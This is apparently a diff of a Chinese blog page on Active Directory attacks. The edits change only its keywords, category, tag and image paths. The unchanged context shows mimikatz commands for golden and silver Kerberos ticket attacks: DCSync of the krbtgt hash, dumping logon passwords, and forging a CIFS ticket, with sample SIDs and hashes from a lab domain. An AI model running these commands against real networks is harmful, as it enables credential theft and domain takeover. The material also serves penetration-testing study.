@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,票据传递," />
+    <meta name="keywords" content="域渗透,域渗透,横向移动," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -257,7 +257,7 @@
 <p>1.获取域 krbtgt 账号的SID值和哈希值，使用mimikatz在域控的服务器上运行</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">privilege::debug</span><br><span class="line">lsadump::dcsync /domain:test.com /user:krbtgt</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/070/image-20210801204306000.png" alt="image-20210801204306000"></p>
+<p><img src="/images/notes/068/image-20210801204306000.png" alt="image-20210801204306000"></p>
 <p>获取到信息</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">域sid:S-1-5-21-1898886572-3514251057-2170645810-502 # 去掉-502就是sid,可以在普通域成员用户计算器上“whoami /user” 获取。</span><br><span class="line">Hash NTLM:366af86fc9512cb268db642a83c45efa</span><br><span class="line">aes256_hmac  : 0461bdf6431acf716ba154e1ebbc4fa17f857ec90fba7aa6f647687913d376a0</span><br></pre></td></tr></table></figure>
 
@@ -271,12 +271,12 @@
 <p>1.获取服务账号的NTLM</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">使用mimikatz获取</span><br><span class="line">privilege::debug</span><br><span class="line">sekulsa::logonPasswords</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/070/image-20210801204306001.jpg" alt="image-20210801204306001"></p>
+<p><img src="/images/notes/068/image-20210801204306001.jpg" alt="image-20210801204306001"></p>
 <p>2.进行白银票据cifs攻击，cifs是共享文件服务</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">使用方法：</span><br><span class="line">kerberos::golden /domain:&lt;域名&gt; /sid:&lt;域 SID&gt; /target:&lt;目标服务器主机名&gt; /service:&lt;服务类型&gt; /rc4:&lt;NTLM Hash&gt; /user:&lt;用户名&gt; /ptt</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">kerberos::golden /domain:test.com /sid:S-1-5-21-2189311154-2766837956-1982445477 /target:WIN2008.test.com /service:cifs /rc4:290c699798b47b809500b3bbd4ed3e2f /user:administrator /ptt</span><br></pre></td></tr></table></figure>
 
 <p>服务类型</p>
-<p><img src="/images/notes/070/image-20210801204306002.jpg" alt="image-20210801204306002"></p>
+<p><img src="/images/notes/068/image-20210801204306002.jpg" alt="image-20210801204306002"></p>
 <h3 id="总结："><a href="#总结：" class="headerlink" title="总结："></a>总结：</h3><p>区别</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">黄金票据：通过抓取域控中krbtgt账号的hash 来伪造TGT票据，该票据可以访问所有主机上的所有服务</span><br><span class="line">白银票据：通过抓取域控服务hash 在clinet端以普通域用户生成来伪造TGS票据，票据只能访问指定的target机器中指定的服务。</span><br></pre></td></tr></table></figure>
 
@@ -325,8 +325,8 @@
           </span>
           
           <span class="span--tag">
-            <a href="/tags/%E7%A5%A8%E6%8D%AE%E4%BC%A0%E9%80%92/">
-              #票据传递
+            <a href="/tags/%E6%A8%AA%E5%90%91%E7%A7%BB%E5%8A%A8/">
+              #横向移动
             </a>
           </span>
           
